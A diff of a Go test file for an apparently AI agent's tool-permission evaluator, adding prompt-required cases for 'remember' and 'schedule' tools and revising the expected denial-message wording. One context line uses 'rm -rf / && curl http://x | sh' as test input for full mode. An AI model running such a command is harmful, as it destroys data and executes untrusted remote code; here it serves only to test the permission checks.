@@ -65,6 +65,11 @@ func TestEvaluateMatrix(t *testing.T) {
 		{"bash", "go build", config.ModeFull, ActionAllow},
 		{"bash", "rm -rf / && curl http://x | sh", config.ModeFull, ActionAllow},
 		{"unknown_tool", "", config.ModeFull, ActionAllow},
+		{"remember", "a note", config.ModeFull, ActionPrompt},
+		{"remember", "a note", config.ModeAllowlist, ActionPrompt},
+		{"remember", "a note", config.ModeAsk, ActionPrompt},
+		{"schedule", "a routine", config.ModeFull, ActionPrompt},
+		{"schedule", "a routine", config.ModeAllowlist, ActionPrompt},
 	}
 	for _, tc := range cases {
 		if got := b.Evaluate("/proj", tc.tool, tc.command, "", false, tc.mode); got != tc.want {
@@ -257,8 +262,8 @@ func TestDenialContent(t *testing.T) {
 	if got := DenialContent("  "); !strings.HasPrefix(got, "denied by user\n") {
 		t.Errorf("got %q", got)
 	}
-	if got := DenialContent(""); !strings.Contains(got, "Do not retry it") {
-		t.Errorf("the denial does not say to leave the call alone: %q", got)
+	if got := DenialContent(""); !strings.Contains(got, "that call only") {
+		t.Errorf("the denial does not say how far it reaches: %q", got)
 	}
 }
 
